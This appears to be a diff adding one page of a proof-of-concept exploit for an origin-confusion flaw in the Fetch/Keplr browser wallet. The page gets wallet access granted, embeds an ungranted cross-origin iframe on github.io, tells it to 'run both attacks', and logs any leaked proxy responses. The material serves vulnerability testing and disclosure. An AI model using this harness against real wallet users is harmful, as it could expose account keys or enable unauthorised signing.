@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>PoC page A — Fetch Wallet origin-confusion test (top origin)</title>
+<style>body{font-family:monospace;max-width:900px;margin:20px}button{margin:4px;padding:8px}pre{background:#111;color:#0f0;padding:10px;white-space:pre-wrap;word-break:break-all}iframe{width:100%;height:320px;border:2px solid #c00}</style>
+</head>
+<body>
+<h1>PoC A — top origin (granted dApp)</h1>
+<p>Origin: <b id="origin"></b></p>
+<p>This page is the TRUSTED dApp. It gets <code>enable("fetchhub-4")</code> granted, then embeds cross-origin iframe B. B is never granted anything.</p>
+<button id="btnEnable">1. Enable fetchhub-4 (grant origin A)</button>
+<button id="btnControl">2. Control: getKey from top frame</button>
+<button id="btnRunB">3. Tell iframe B to run both attacks</button>
+<h2>Log (verbatim — copy everything)</h2>
+<pre id="log"></pre>
+<h2>Iframe B (different origin)</h2>
+<iframe id="frameB" src="https://ray5367.github.io/fetch-wallet-poc-b/b.html"></iframe>
+<script>
+const logEl = document.getElementById("log");
+function log(s){ const t = new Date().toISOString().slice(11,19); logEl.textContent += "["+t+"] "+s+"\n"; }
+document.getElementById("origin").textContent = location.origin;
+log("origin=" + location.origin);
+log("window.keplr present: " + (!!window.keplr));
+log("window.fetchBrowserWallet present: " + (!!window.fetchBrowserWallet));
+log("window.getOfflineSigner present: " + (typeof window.getOfflineSigner));
+
+// Any proxy response landing on THIS window — including answers to B's
+// requests posted to parent — shows up here.
+window.addEventListener("message", (e) => {
+  if (e.data && e.data.type === "fetchai:proxy-response-v1") {
+    log("PROXY-RESPONSE on A: " + JSON.stringify(e.data));
+  }
+  if (e.data && e.data.type === "poc-b-log") {
+    log("[B] " + e.data.text);
+  }
+});
+
+document.getElementById("btnEnable").onclick = async () => {
+  try {
+    log("calling keplr.enable('fetchhub-4') ...");
+    await window.keplr.enable("fetchhub-4");
+    log("enable OK — origin A granted for fetchhub-4");
+  } catch (err) { log("enable ERROR: " + (err && err.message ? err.message : err)); }
+};
+
+document.getElementById("btnControl").onclick = async () => {
+  try {
+    const k = await window.keplr.getKey("fetchhub-4");
+    log("CONTROL getKey OK: " + JSON.stringify(k));
+  } catch (err) { log("CONTROL getKey ERROR: " + (err && err.message ? err.message : err)); }
+};
+
+document.getElementById("btnRunB").onclick = () => {
+  const f = document.getElementById("frameB");
+  f.contentWindow.postMessage({type: "poc-run"}, "https://ray5367.github.io");
+  log("sent poc-run to iframe B");
+};
+</script>
+</body>
+</html>
